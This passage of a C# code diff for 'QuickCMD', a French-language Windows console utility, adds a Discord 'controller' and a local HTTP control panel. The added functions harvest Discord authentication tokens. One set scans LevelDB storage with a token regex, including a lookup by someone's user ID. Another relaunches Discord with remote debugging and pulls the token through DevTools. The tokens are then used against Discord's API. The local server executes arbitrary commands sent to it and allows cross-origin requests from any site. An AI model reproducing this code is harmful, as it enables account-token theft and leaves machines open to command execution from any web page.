+                    int idx; if(!int.TryParse(Console.ReadLine(),out idx)||idx<0||idx>=tables.Length) continue;
+                    try {
+                        string json=File.ReadAllText(tables[idx]);
+                        Console.WriteLine("\n  Contenu de "+Path.GetFileNameWithoutExtension(tables[idx])+":");
+                        Console.WriteLine("  "+json);
+                    } catch(Exception ex) { Console.WriteLine("  Erreur: "+ex.Message); }
+                    Any();
+                }
+                else if(s=="3") {
+                    if(tables.Length==0) { Console.WriteLine("  Aucune table."); Any(); continue; }
+                    Console.WriteLine("\n  Tables disponibles:");
+                    for(int i=0;i<tables.Length;i++) Console.WriteLine("  ["+i+"] "+Path.GetFileNameWithoutExtension(tables[i]));
+                    Console.Write("\n  Choix: ");
+                    int idx; if(!int.TryParse(Console.ReadLine(),out idx)||idx<0||idx>=tables.Length) continue;
+                    Console.WriteLine("  Entre les donnees au format JSON (ex: {\"nom\":\"X\",\"age\":\"25\"}):");
+                    Console.Write("  > ");
+                    string entry=Console.ReadLine().Trim();
+                    if(entry.Length==0) continue;
+                    if(!entry.StartsWith("{")) entry="{"+entry+"}";
+                    try {
+                        string json=File.ReadAllText(tables[idx]);
+                        if(json=="[]") json=json.TrimEnd(']');
+                        else json=json.TrimEnd(']')+",";
+                        json+=entry+"]";
+                        File.WriteAllText(tables[idx],json);
+                        Console.ForegroundColor=ConsoleColor.Green; Console.WriteLine("  Entree ajoutee."); Re();
+                    } catch(Exception ex) { Console.WriteLine("  Erreur: "+ex.Message); }
+                    Any();
+                }
+                else if(s=="4") {
+                    if(tables.Length==0) { Console.WriteLine("  Aucune table."); Any(); continue; }
+                    Console.WriteLine("\n  Tables disponibles:");
+                    for(int i=0;i<tables.Length;i++) Console.WriteLine("  ["+i+"] "+Path.GetFileNameWithoutExtension(tables[i]));
+                    Console.Write("\n  Supprimer: ");
+                    int idx; if(!int.TryParse(Console.ReadLine(),out idx)||idx<0||idx>=tables.Length) continue;
+                    try { File.Delete(tables[idx]); Console.WriteLine("  Table supprimee."); } catch(Exception ex) { Console.WriteLine("  Erreur: "+ex.Message); }
+                    Any();
+                }
+                else if(s=="5") {
+                    if(tables.Length==0) { Console.WriteLine("  Aucune table."); Any(); continue; }
+                    Console.WriteLine("\n  Tables:");
+                    foreach(string t in tables) {
+                        try { string c=File.ReadAllText(t); int n=0; for(int i=0;i<c.Length;i++) if(c[i]=='{') n++; Console.WriteLine("  "+Path.GetFileNameWithoutExtension(t)+" ("+n+" entrees)"); }
+                        catch { Console.WriteLine("  "+Path.GetFileNameWithoutExtension(t)+" (erreur)"); }
+                    }
+                    Any();
+                }
             }
         }
 
@@ -2021,11 +2911,11 @@ namespace QuickCMD
         //  EXTENSIONS & AVANCE
         // ================================================================
         static void MenuExtensions() {
-            string[] items = {"API HTTP locale (serveur local)","Systeme de plugins (.dll/.bat/.ps1)","Discord RPC + Webhook","Systeme de logs","Mises a jour automatiques","Creer lanceur Win+R (hack)"};
+            string[] items = {"API HTTP locale (serveur local)","Systeme de plugins (.dll/.bat/.ps1)","Discord RPC + Webhook","Systeme de logs","Mises a jour automatiques","Lanceurs Win+R (10 lanceurs)","Commandes Slash Discord"};
             while(true) {
                 int sel=MenuSelect("EXTENSIONS & AVANCE", items);
                 if(sel<0) return;
-                if(sel==0) RunLocalAPI(); else if(sel==1) RunPluginSystem(); else if(sel==2) RunDiscordRPC(); else if(sel==3) RunLogSystem(); else if(sel==4) RunAutoUpdate(); else if(sel==5) RunCreateLauncher();
+                if(sel==0) RunLocalAPI(); else if(sel==1) RunPluginSystem(); else if(sel==2) RunDiscordRPC(); else if(sel==3) RunLogSystem(); else if(sel==4) RunAutoUpdate(); else if(sel==5) RunCreateLauncher(); else if(sel==6) RunSlashManager();
             }
         }
 
@@ -2099,7 +2989,13 @@ namespace QuickCMD
                     string q=req.QueryString["cmd"];
                     string data="";
                     if(path=="/status") {
-                        data="{\"status\":\"ok\",\"version\":\""+currentVersion+"\",\"uptime\":\""+DateTime.Now.ToString("HH:mm:ss")+"\"}";
+                        string hn=Environment.MachineName, un=Environment.UserName;
+                        data="{\"status\":\"ok\",\"version\":\""+currentVersion+"\",\"host\":\""+hn+"\",\"user\":\""+un+"\",\"uptime\":\""+DateTime.Now.ToString("HH:mm:ss")+"\"}";
+                        resp.ContentType="application/json";
+                    }
+                    else if(path=="/sysinfo") {
+                        string os=Environment.OSVersion.VersionString, hn=Environment.MachineName, un=Environment.UserName;
+                        data="{\"os\":\""+os.Replace("\"","'")+"\",\"host\":\""+hn+"\",\"user\":\""+un+"\"}";
                         resp.ContentType="application/json";
                     }
                     else if(path=="/execute" && !string.IsNullOrEmpty(q)) {
@@ -2130,7 +3026,52 @@ namespace QuickCMD
                         resp.ContentType="application/json";
                     }
                     else {
-                        data="<html><body><h1>QuickCMD API</h1><p>Endpoints: /status, /execute?cmd=..., /theme?id=...</p></body></html>";
+                        data="<html><head><meta charset='UTF-8'><title>QuickCMD - Controle</title>"+
+                            "<style>*{margin:0;padding:0;box-sizing:border-box}body{font:14px/1.4 'Segoe UI',sans-serif;background:#0a0a0f;color:#0f0;padding:20px}"+
+                            "h1{color:#0f0;border-bottom:1px solid #0f0;padding-bottom:10px;margin-bottom:20px;font-size:22px}"+
+                            ".card{background:#111;border:1px solid #0f0;border-radius:8px;padding:15px;margin-bottom:15px}"+
+                            ".card h2{font-size:16px;margin-bottom:10px;color:#0f0}"+
+                            "label{display:block;margin:8px 0 4px;color:#8f8}input[type=text],select{width:100%;padding:8px;background:#000;border:1px solid #0f0;color:#0f0;border-radius:4px}"+
+                            "button{background:#0f0;color:#000;border:none;padding:8px 20px;border-radius:4px;cursor:pointer;font-weight:bold;margin-top:8px}"+
+                            "button:hover{background:#0c0}pre{background:#000;padding:10px;border-radius:4px;border:1px solid #0f0;overflow:auto;max-height:300px;font-size:12px;margin-top:10px;white-space:pre-wrap}"+
+                            ".status{display:grid;grid-template-columns:auto 1fr;gap:4px 12px;font-size:13px}"+
+                            ".status span:nth-child(odd){color:#8f8}.badge{display:inline-block;background:#0f0;color:#000;padding:2px 8px;border-radius:3px;font-size:11px;font-weight:bold}"+
+                            "a{color:#0f0}</style></head><body>"+
+                            "<h1>QuickCMD - Panneau de controle &lt;span class='badge'&gt;v"+currentVersion.Replace("v","")+"&lt;/span&gt;</h1>"+
+                            "<div class='card'><h2>&gt; Statut systeme</h2><div class='status' id='status'></div></div>"+
+                            "<div class='card'><h2>&gt; Execute commande</h2>"+
+                            "<input type='text' id='cmd' placeholder='cmd /c ...' onkeydown='if(event.key===\"Enter\")exec()'/>"+
+                            "<button onclick='exec()'>EXECUTER</button><pre id='output'></pre></div>"+
+                            "<div class='card'><h2>&gt; Execution rapide</h2>"+
+                            "<button onclick='run(\"ipconfig\")' style='margin-right:5px'>ipconfig</button>"+
+                            "<button onclick='run(\"systeminfo|findstr /B /C:\\\"OS Name\\\" /C:\\\"Total Physical\\\"\")' style='margin-right:5px'>Systeme</button>"+
+                            "<button onclick='run(\"tasklist\")' style='margin-right:5px'>Processus</button>"+
+                            "<button onclick='run(\"netstat -an\")' style='margin-right:5px'>Connexions</button>"+
+                            "<button onclick='run(\"dir C:\\\\\")' style='margin-right:5px'>Disque C</button></div>"+
+                            "<div class='card'><h2>&gt; Actions</h2>"+
+                            "<button onclick='run(\"shutdown /s /f /t 10\")' style='margin-right:5px'>Eteindre</button>"+
+                            "<button onclick='run(\"shutdown /r /f /t 10\")' style='margin-right:5px'>Redemarrer</button>"+
+                            "<button onclick='run(\"rundll32.exe user32.dll,LockWorkStation\")' style='margin-right:5px'>Verrouiller</button>"+
+                            "<button onclick='run(\"taskkill /F /IM discord.exe\")' style='margin-right:5px'>Kill Discord</button></div>"+
+                            "<script>"+
+                            "Promise.all(["+
+                            "fetch('/status').then(r=>r.json()),"+
+                            "fetch('/sysinfo').then(r=>r.json())"+
+                            "]).then(function(d){"+
+                            "var s=d[0],i=d[1];"+
+                            "document.getElementById('status').innerHTML="+
+                            "'<span>Status</span><span>'+s.status+'</span>"+
+                            "'<span>Version</span><span>'+s.version+'</span>"+
+                            "'<span>Host</span><span>'+i.host+'</span>"+
+                            "'<span>Utilisateur</span><span>'+i.user+'</span>"+
+                            "'<span>OS</span><span>'+i.os+'</span>"+
+                            "'<span>Uptime</span><span>'+s.uptime+'</span>';});"+
+                            "function exec(){var c=document.getElementById('cmd').value;if(!c)return;run(c);}"+
+                            "function run(c){document.getElementById('output').textContent='Execution...';"+
+                            "fetch('/api/execute?cmd='+encodeURIComponent(c)).then(r=>r.json()).then(d=>{"+
+                            "var o='> '+c+'\\n\\n'+d.output;if(d.error)o='Erreur: '+d.error;"+
+                            "document.getElementById('output').textContent=o;});}"+
+                            "</script></body></html>";
                         resp.ContentType="text/html";
                     }
                     resp.Headers.Add("Access-Control-Allow-Origin","*");
@@ -2385,6 +3326,906 @@ namespace QuickCMD
             }
         }
 
+        static void RunDiscordController() {
+            ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("CONTROLEUR DISCORD");
+            string local=Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            string[,] discs={{"Stable",local+"\\Discord","Discord.exe","Discord"},{"PTB",local+"\\DiscordPTB","DiscordPTB.exe","DiscordPTB"},{"Canary",local+"\\DiscordCanary","DiscordCanary.exe","DiscordCanary"}};
+            string[] exePaths={null,null,null};
+            string[] versions={null,null,null};
+            for(int i=0;i<3;i++) {
+                if(!Directory.Exists(discs[i,1])) continue;
+                foreach(string d in Directory.GetDirectories(discs[i,1],"app-*")) {
+                    string exe=d+"\\"+discs[i,2];
+                    if(File.Exists(exe)) { exePaths[i]=exe; versions[i]=Path.GetFileName(d).Replace("app-","v"); break; }
+                }
+            }
+            while(true) {
+                ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("CONTROLEUR DISCORD");
+                Console.WriteLine("  Installations:\n");
+                for(int i=0;i<3;i++) {
+                    string ok=exePaths[i]!=null?"[OK]":"[--]";
+                    Console.WriteLine("  ["+(i+1)+"] "+discs[i,0]+" "+ok+" "+(versions[i]??""));
+                }
+                Console.WriteLine("");
+                Process[] procs=Process.GetProcessesByName("Discord");
+                Process[] ptb=Process.GetProcessesByName("DiscordPTB");
+                Process[] can=Process.GetProcessesByName("DiscordCanary");
+                Console.WriteLine("  Etat: "+(procs.Length>0?"Stable actif":"Stable arrete")+" | "+(ptb.Length>0?"PTB actif":"PTB arrete")+" | "+(can.Length>0?"Canary actif":"Canary arrete"));
+                Console.WriteLine("\n  [1-3] Lancer version   [K] Tout tuer");
+                Console.WriteLine("  [M] Envoyer message    [C] Custom mod");
+                Console.WriteLine("  [I] Installer mods     [X] Tout tuer + relancer");
+                Console.WriteLine("  [W] Raccourci Win+R    [T] Token par UserID");
+                Console.WriteLine("  [B] Bot Discord "+(discordBotRunning?"[ACTIF]":"[INACTIF]"));
+                Console.WriteLine("  [0] Retour\n");
+                string s=Console.ReadLine().ToLower();
+                if(s=="0") return;
+                if(s=="k") {
+                    Console.Write("  Arret... ");
+                    try{foreach(var p in procs)p.Kill();}catch{} try{foreach(var p in ptb)p.Kill();}catch{} try{foreach(var p in can)p.Kill();}catch{}
+                    Console.WriteLine("OK"); Any(); continue;
+                }
+                if(s=="x") {
+                    Console.Write("  Arret... ");
+                    try{foreach(var p in procs)p.Kill();}catch{} try{foreach(var p in ptb)p.Kill();}catch{} try{foreach(var p in can)p.Kill();}catch{}
+                    Console.WriteLine("OK"); Thread.Sleep(2000);
+                    Console.Write("  Relance... ");
+                    for(int i=0;i<3;i++) { if(exePaths[i]!=null) try{Process.Start(new ProcessStartInfo{FileName=exePaths[i],UseShellExecute=true});}catch{} }
+                    Console.WriteLine("OK"); Any(); continue;
+                }
+                if(s=="w") {
+                    string exePath=System.Reflection.Assembly.GetExecutingAssembly().Location;
+                    string bf=appDir+"\\quickcmd_quest.vbs";
+                    if(File.Exists(bf)) { File.Delete(bf); Console.WriteLine("  Raccourci Win+R supprime."); }
+                    else {
+                        try {
+                            if(!Directory.Exists(appDir)) Directory.CreateDirectory(appDir);
+                            string vbs="CreateObject(\"Shell.Application\").ShellExecute \""+exePath.Replace("\\","\\\\")+"\", \"/quest\", \"\", \"runas\", 0";
+                            File.WriteAllText(bf, vbs);
+                            Console.WriteLine("  Raccourci Win+R cree ! (tapez 'quickcmd_quest' dans Win+R)");
+                        } catch(Exception ex) { Console.WriteLine("  Erreur: "+ex.Message); }
+                    }
+                    Any(); continue;
+                }
+                if(s=="m") {
+                    string token=null;
+                    Console.Write("  Recherche token LevelDB... ");
+                    token=FindDiscordTokenLevelDB();
+                    if(token!=null) { Console.ForegroundColor=ConsoleColor.Green; Console.WriteLine("trouve !"); Re(); }
+                    else {
+                        Console.WriteLine("introuvable");
+                        int retries=0;
+                        while(token==null&&retries<3) {
+                            retries++;
+                            if(retries>1) Console.WriteLine("\n  Nouvelle tentative ("+retries+"/3)...");
+                            Console.Write("  [D] Extraction via DevTools  [M] Saisir manuellement  > ");
+                            string r=Console.ReadLine().ToLower();
+                            if(r=="m") break;
+                            if(r=="d") { token=FindDiscordTokenDevTools(); }
+                        }
+                    }
+                    if(token==null) {
+                        Console.WriteLine("\n  Pour obtenir votre token:");
+                        Console.WriteLine("  1. Discord: Ctrl+Maj+I (DevTools)");
+                        Console.WriteLine("  2. Console: (webpackChunkdiscord_app.push([[Symbol()]],{},r=>r).c.find(x=>x.exports?.A?.getToken).exports.A.getToken())");
+                        Console.WriteLine("  3. Copiez-le ici:\n");
+                        Console.Write("  Token: ");
+                        token=Console.ReadLine().Trim();
+                        if(token.Length==0) continue;
+                    }
+                    RunDiscordMessaging(token);
+                    continue;
+                }
+                if(s=="i") {
+                    if(exePaths[0]==null&&exePaths[1]==null&&exePaths[2]==null) { Console.WriteLine("  Aucune installation Discord trouvee."); Any(); continue; }
+                    int dv=0;
+                    Console.WriteLine("\n  Quelle version Discord?");
+                    for(int i=0;i<3;i++) { if(exePaths[i]!=null) Console.WriteLine("  ["+(i+1)+"] "+discs[i,0]); }
+                    Console.Write("  > "); dv=int.Parse(Console.ReadLine())-1;
+                    if(dv<0||dv>2||exePaths[dv]==null) continue;
+                    string discordDir=Path.GetDirectoryName(exePaths[dv]);
+                    Console.WriteLine("\n  Mods disponibles:\n");
+                    Console.WriteLine("  [1] BetterDiscord  (plugins + themes + CSS)");
+                    Console.WriteLine("  [2] Vencord        (leger, moderne)");
+                    Console.WriteLine("  [3] GooseMod       (modulaire)");
+                    Console.Write("  > ");
+                    string ms=Console.ReadLine();
+                    string modName="", modUrl="", modExe="";
+                    if(ms=="1") { modName="BetterDiscord"; modUrl="https://github.com/BetterDiscord/Installer/releases/latest/download/BetterDiscord-Windows.exe"; modExe="BetterDiscord-Windows.exe"; }
+                    else if(ms=="2") { modName="Vencord"; modUrl="https://github.com/Vencord/Installer/releases/latest/download/VencordInstaller.exe"; modExe="VencordInstaller.exe"; }
+                    else if(ms=="3") { modName="GooseMod"; modUrl="https://github.com/GooseMod/GooseMod-Installer/releases/latest/download/GooseMod-Installer.exe"; modExe="GooseMod-Installer.exe"; }
+                    else continue;
+                    Console.WriteLine("\n  [I] Installer "+modName+"   [U] Desinstaller   [0] Retour");
+                    string act=Console.ReadLine().ToLower();
+                    if(act=="0") continue;
+                    string tmpDir=Path.GetTempPath()+"QuickCMD_Mods";
+                    if(!Directory.Exists(tmpDir)) Directory.CreateDirectory(tmpDir);
+                    string installerPath=tmpDir+"\\"+modExe;
+                    if(!File.Exists(installerPath)) {
+                        Console.Write("  Telechargement de "+modName+"... ");
+                        try {
+                            WebClient wc=new WebClient();
+                            wc.DownloadFile(modUrl,installerPath);
+                            Console.WriteLine("OK");
+                        } catch(Exception ex) { Console.WriteLine("ECHEC: "+ex.Message); Any(); continue; }
+                    }
+                    if(act=="i") {
+                        Console.Write("  Installation... ");
+                        try {
+                            ProcessStartInfo psi=new ProcessStartInfo(installerPath,"-install -dir \""+discordDir+"\""){UseShellExecute=true,Verb="runas"};
+                            Process.Start(psi);
+                            Console.WriteLine("OK");
+                            Console.WriteLine("  "+modName+" installe sur "+discs[dv,0]+" !");
+                            Console.WriteLine("  Verifie dans Discord: Parametres > "+modName);
+                        } catch(Exception ex) { Console.WriteLine("ECHEC: "+ex.Message); }
+                    } else if(act=="u") {
+                        Console.Write("  Desinstallation... ");
+                        try {
+                            ProcessStartInfo psi=new ProcessStartInfo(installerPath,"-uninstall -dir \""+discordDir+"\""){UseShellExecute=true,Verb="runas"};
+                            Process.Start(psi);
+                            Console.WriteLine("OK");
+                            Console.WriteLine("  "+modName+" retire de "+discs[dv,0]+" !");
+                        } catch(Exception ex) { Console.WriteLine("ECHEC: "+ex.Message); }
+                    }
+                    Any(); continue;
+                }
+                if(s=="c") {
+                    if(exePaths[0]==null&&exePaths[1]==null&&exePaths[2]==null) { Console.WriteLine("  Aucun Discord trouve."); Any(); continue; }
+                    RunCustomMod(discs, exePaths);
+                    continue;
+                }
+                if(s=="b") {
+                    if(discordBotRunning) {
+                        Console.Write("  Arreter le bot ? (O/n) ");
+                        if(Console.ReadKey(true).KeyChar!='n') {
+                            discordBotRunning=false;
+                            if(discordBotThread!=null&&discordBotThread.IsAlive) try{discordBotThread.Abort();}catch{}
+                            Console.WriteLine("\n  Bot arrete.");
+                        }
+                    } else {
+                        RunDiscordBot();
+                    }
+                    continue;
+                }
+                if(s=="t") {
+                    FindTokenByUserID();
+                    continue;
+                }
+                int idx=-1;
+                if(int.TryParse(s,out idx)&&idx>=1&&idx<=3) {
+                    idx--;
+                    if(exePaths[idx]==null) { Console.WriteLine("  Non installe."); Any(); continue; }
+                    try { Process.Start(new ProcessStartInfo{FileName=exePaths[idx],UseShellExecute=true}); Console.WriteLine("  Lancement "+discs[idx,0]+"..."); }
+                    catch(Exception ex) { Console.WriteLine("  Erreur: "+ex.Message); }
+                    Any();
+                }
+            }
+        }
+
+        static void FindTokenByUserID() {
+            ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("TOKEN PAR USER ID");
+            Console.WriteLine("  Scanne le stockage local Discord pour retrouver\n  un token appartenant a un User ID specifique.\n");
+            Console.Write("  User ID Discord (ex: 123456789012345678): ");
+            string uid=Console.ReadLine().Trim();
+            if(uid.Length==0) { Any(); return; }
+            Console.Write("\n  Recherche dans LevelDB... ");
+            string token=null, foundIn=null;
+            string local=Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            string[] bases={local+"\\Discord",local+"\\DiscordPTB",local+"\\DiscordCanary"};
+            string pat=@"[a-zA-Z0-9_-]{24,28}\.[a-zA-Z0-9_-]{6}\.[a-zA-Z0-9_-]{27,39}|mfa\.[a-zA-Z0-9_-]{72,}";
+            foreach(string b in bases) {
+                string ldb=b+"\\Local Storage\\leveldb";
+                if(!Directory.Exists(ldb)) continue;
+                foreach(string f in Directory.GetFiles(ldb,"*.log")) {
+                    try {
+                        string txt=File.ReadAllText(f,Encoding.UTF8);
+                        if(txt.Contains(uid)) {
+                            Match m=Regex.Match(txt,pat);
+                            if(m.Success) { token=m.Value; foundIn=f; break; }
+                        }
+                    } catch {}
+                }
+                if(token!=null) break;
+                foreach(string f in Directory.GetFiles(ldb,"*.ldb")) {
+                    try {
+                        using(FileStream fs=File.OpenRead(f)) {
+                            byte[] buf=new byte[fs.Length];
+                            fs.Read(buf,0,buf.Length);
+                            string txt=Encoding.UTF8.GetString(buf);
+                            if(txt.Contains(uid)) {
+                                Match m=Regex.Match(txt,pat);
+                                if(m.Success) { token=m.Value; foundIn=f; break; }
+                            }
+                        }
+                    } catch {}
+                }
+                if(token!=null) break;
+            }
+            if(token!=null) {
+                Console.ForegroundColor=ConsoleColor.Green; Console.WriteLine("TROUVE !"); Re();
+                Console.WriteLine("\n  User ID: "+uid);
+                Console.WriteLine("  Token:   "+token);
+                Console.WriteLine("  Source:  "+foundIn);
+                Console.Write("\n  [C] Copier (fichier)  [0] Retour  > ");
+                string act=Console.ReadLine().ToLower();
+                if(act=="c") {
+                    try {
+                        string fp=appDir+"\\token_"+uid+".txt";
+                        File.WriteAllText(fp,token);
+                        Console.WriteLine("  Token sauvegarde dans:\n  "+fp);
+                        Process.Start(new ProcessStartInfo{FileName=fp,UseShellExecute=true});
+                    } catch(Exception ex) { Console.WriteLine("  Erreur: "+ex.Message); }
+                }
+            } else {
+                Console.WriteLine("introuvable");
+                Console.WriteLine("\n  Aucun fichier contenant l'User ID '"+uid+"' n'a ete trouve.");
+                Console.WriteLine("  Causes possibles:");
+                Console.WriteLine("  - L'User ID est incorrect");
+                Console.WriteLine("  - Aucun compte Discord avec cet ID n'est connecte");
+                Console.WriteLine("  - Les fichiers LevelDB sont corrompus ou absents");
+            }
+            Any();
+        }
+
+        static string FindDiscordTokenLevelDB() {
+            string local=Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            string[] bases={local+"\\Discord",local+"\\DiscordPTB",local+"\\DiscordCanary"};
+            string pat=@"[a-zA-Z0-9_-]{24,28}\.[a-zA-Z0-9_-]{6}\.[a-zA-Z0-9_-]{27,39}|mfa\.[a-zA-Z0-9_-]{72,}";
+            foreach(string b in bases) {
+                string ldb=b+"\\Local Storage\\leveldb";
+                if(!Directory.Exists(ldb)) continue;
+                foreach(string f in Directory.GetFiles(ldb,"*.log")) {
+                    try {
+                        string txt=File.ReadAllText(f,Encoding.UTF8);
+                        Match m=Regex.Match(txt,pat);
+                        if(m.Success) return m.Value;
+                    } catch {}
+                }
+                foreach(string f in Directory.GetFiles(ldb,"*.ldb")) {
+                    try {
+                        using(FileStream fs=File.OpenRead(f)) {
+                            byte[] buf=new byte[fs.Length];
+                            fs.Read(buf,0,buf.Length);
+                            string txt=Encoding.UTF8.GetString(buf);
+                            Match m=Regex.Match(txt,pat);
+                            if(m.Success) return m.Value;
+                        }
+                    } catch {}
+                }
+            }
+            return null;
+        }
+
+        static string FindDiscordTokenDevTools() {
+            string local=Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            string[,] discs={{"Discord",local+"\\Discord"},{"DiscordPTB",local+"\\DiscordPTB"},{"DiscordCanary",local+"\\DiscordCanary"}};
+            string exePath=null, procName=null;
+            for(int i=0;i<3;i++) {
+                if(!Directory.Exists(discs[i,1])) continue;
+                foreach(string d in Directory.GetDirectories(discs[i,1],"app-*")) {
+                    string exe=d+"\\"+discs[i,0]+".exe";
+                    if(File.Exists(exe)) { exePath=exe; procName=discs[i,0]; break; }
+                }
+                if(exePath!=null) break;
+            }
+            if(exePath==null) return null;
+            Console.Write("  Extraction via DevTools ("+procName+")... ");
+            try {
+                foreach(var p in Process.GetProcessesByName(procName)) { try{p.Kill();}catch{} }
+                Thread.Sleep(2000);
+                Process.Start(new ProcessStartInfo{FileName=exePath,Arguments="--remote-debugging-port=9222",UseShellExecute=true});
+                string wsUrl=null;
+                using(WebClient wc=new WebClient()) {
+                    for(int i=0;i<30;i++) { try{
+                        string json=wc.DownloadString("http://localhost:9222/json");
+                        int p=0; while(true) { p=json.IndexOf("\"webSocketDebuggerUrl\"",p); if(p<0) break;
+                            int s=json.IndexOf('\"',p+22)+1; int e=json.IndexOf('\"',s);
+                            string url=json.Substring(s,e-s).Replace("\\/","/");
+                            if(url.Contains("/page/")) { wsUrl=url; break; } p=e+1; }
+                        if(wsUrl!=null) break;
+                    }catch{} Thread.Sleep(1000); }
+                }
+                if(wsUrl==null) { Console.WriteLine("pas de debug"); return null; }
+                Thread.Sleep(5000);
+                var cts=new CancellationTokenSource(30000);
+                using(ClientWebSocket ws=new ClientWebSocket()) {
+                    ws.ConnectAsync(new Uri(wsUrl),cts.Token).GetAwaiter().GetResult();
+                    string js="var t=localStorage.getItem('token')||(webpackChunkdiscord_app.push([[Symbol()]],{},r=>r).c.find(x=>x.exports&&x.exports.A&&x.exports.A.getToken)||{}).exports?.A?.getToken();t";
+                    string cmd="{\"id\":1,\"method\":\"Runtime.evaluate\",\"params\":{\"expression\":"+JsonEncode(js)+",\"returnByValue\":true,\"awaitPromise\":true}}";
+                    byte[] buf=Encoding.UTF8.GetBytes(cmd);
+                    ws.SendAsync(new ArraySegment<byte>(buf,0,buf.Length),WebSocketMessageType.Text,true,cts.Token).GetAwaiter().GetResult();
+                    var rbuf=new byte[65536];
+                    var result=ws.ReceiveAsync(new ArraySegment<byte>(rbuf,0,rbuf.Length),cts.Token).GetAwaiter().GetResult();
+                    string resp=Encoding.UTF8.GetString(rbuf,0,result.Count);
+                    int vi=resp.IndexOf("\"value\":\"");
+                    if(vi>=0) { vi+=9; int ve=resp.IndexOf('\"',vi); string tok=resp.Substring(vi,ve-vi);
+                        if(tok.Length>50) { Console.ForegroundColor=ConsoleColor.Green; Console.WriteLine("token OK"); Re(); ws.CloseAsync(WebSocketCloseStatus.NormalClosure,"",CancellationToken.None).GetAwaiter().GetResult(); return tok; } }
+                    Console.WriteLine("token non trouve dans la reponse");
+                }
+            } catch(Exception ex) { Console.WriteLine("erreur: "+ex.Message); }
+            return null;
+        }
+
+        static void RunDiscordMessaging(string token) {
+            string myId="", myName="";
+            while(true) {
+                if(string.IsNullOrWhiteSpace(token)) {
+                    Console.WriteLine("  Token invalide."); Any(); return;
+                }
+                try {
+                    WebClient wc=new WebClient(); wc.Headers.Add("Authorization",token);
+                    string me=wc.DownloadString("https://discord.com/api/v9/users/@me");
+                    myId=ExtractId(me);
+                    int i=me.IndexOf("\"username\":\""); if(i>=0) { i+=12; int e=me.IndexOf('\"',i); myName=me.Substring(i,e-i); }
+                    break;
+                } catch(WebException wex) {
+                    string err="";
+                    try{using(StreamReader sr=new StreamReader(wex.Response.GetResponseStream())){err=sr.ReadToEnd();}}catch{err=wex.Message;}
+                    Console.WriteLine("  Erreur API: "+err);
+                    Console.Write("  [R] Reessayer  [N] Nouveau token  [0] Retour  > ");
+                    string c=Console.ReadLine().ToLower();
+                    if(c=="0") return;
+                    if(c=="n") { Console.Write("  Token: "); token=Console.ReadLine().Trim(); continue; }
+                    if(c=="r") continue;
+                    return;
+                } catch(Exception ex) { Console.WriteLine("  Erreur: "+ex.Message); Any(); return; }
+            }
+            // Charger guilds
+            string guildsJson="";
+            try { WebClient wc=new WebClient(); wc.Headers.Add("Authorization",token); guildsJson=wc.DownloadString("https://discord.com/api/v9/users/@me/guilds"); } catch {}
+            while(true) {
+                ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("DISCORD CHAT - "+myName);
+                Console.Write("  Token: "); Acc(); Console.Write(token.Substring(0,Math.Min(24,token.Length))+"..."); Re();
+                Console.Write("  |  ID: "); Acc(); Console.WriteLine(myId); Re();
+                Console.WriteLine("  " + new string('\u2500',Math.Min(50,Console.WindowWidth-4)));
+                Console.ForegroundColor=ConsoleColor.Cyan; Console.WriteLine("  \u25b6 [1] Liste serveurs (+ channels)"); Re();
+                Console.WriteLine("  \u25b6 [2] Message rapide (channel ID)");
+                Console.WriteLine("  \u25b6 [3] Lire messages d'un channel");
+                Console.WriteLine("  \u25b6 [4] Chat interactif");
+                Console.ForegroundColor=ConsoleColor.DarkGray; Console.WriteLine("  \u25b6 [0] Retour\n"); Re();
+                string opt=Console.ReadLine();
+                if(opt=="0") return;
+                if(opt=="1") {
+                    // Parse guilds
+                    string[] guildBlocks=guildsJson.Split(new string[]{"{\"id\":"},StringSplitOptions.RemoveEmptyEntries);
+                    if(guildBlocks.Length<2) { Console.WriteLine("  Aucun serveur trouve."); Any(); continue; }
+                    var guilds=new System.Collections.Generic.List<string[]>();
+                    for(int gi=1;gi<guildBlocks.Length;gi++) {
+                        string g=guildBlocks[gi];
+                        int idS=g.IndexOf('\"')+1; int idE=g.IndexOf('\"',idS);
+                        string gid=g.Substring(idS,idE-idS);
+                        int nS=g.IndexOf("\"name\":\"")+8; int nE=g.IndexOf('\"',nS);
+                        string gname=g.Substring(nS,nE-nS);
+                        guilds.Add(new string[]{gid,gname});
+                    }
+                    Console.WriteLine("\n  Serveurs:\n");
+                    for(int gi=0;gi<guilds.Count;gi++) Console.WriteLine("  ["+(gi+1)+"] "+guilds[gi][1]+" ("+guilds[gi][0]+")");
+                    Console.Write("\n  > ");
+                    string gsel=Console.ReadLine(); int gidx;
+                    if(!int.TryParse(gsel,out gidx)||gidx<1||gidx>guilds.Count) continue;
+                    gidx--;
+                    // Get channels
+                    string chJson="";
+                    try { WebClient wc2=new WebClient(); wc2.Headers.Add("Authorization",token); chJson=wc2.DownloadString("https://discord.com/api/v9/guilds/"+guilds[gidx][0]+"/channels"); } catch {}
+                    string[] chBlocks=chJson.Split(new string[]{"{\"id\":"},StringSplitOptions.RemoveEmptyEntries);
+                    Console.WriteLine("\n  Channels textuels:\n");
+                    for(int ci=1;ci<chBlocks.Length;ci++) {
+                        string c=chBlocks[ci];
+                        int typeS=c.IndexOf("\"type\":")+7; int typeE=c.IndexOf(',',typeS);
+                        int ctype; int.TryParse(c.Substring(typeS,typeE-typeS).Trim(),out ctype);
+                        if(ctype!=0) continue;
+                        int idS=c.IndexOf('\"')+1; int idE=c.IndexOf('\"',idS);
+                        string cid=c.Substring(idS,idE-idS);
+                        int nS=c.IndexOf("\"name\":\"")+8; int nE=c.IndexOf('\"',nS);
+                        string cname=c.Substring(nS,nE-nS);
+                        Console.WriteLine("  #"+cname+" ("+cid+")");
+                    }
+                    Any();
+                }
+                else if(opt=="2") {
+                    Console.Write("  Channel ID: "); string ch=Console.ReadLine().Trim(); if(ch.Length==0) continue;
+                    Console.Write("  Message: "); string msg=Console.ReadLine(); if(msg.Length==0) continue;
+                    try {
+                        WebClient wc=new WebClient(); wc.Headers.Add("Authorization",token); wc.Headers.Add("Content-Type","application/json");
+                        string json="{\"content\":\""+msg.Replace("\\","\\\\").Replace("\"","\\\"")+"\"}";
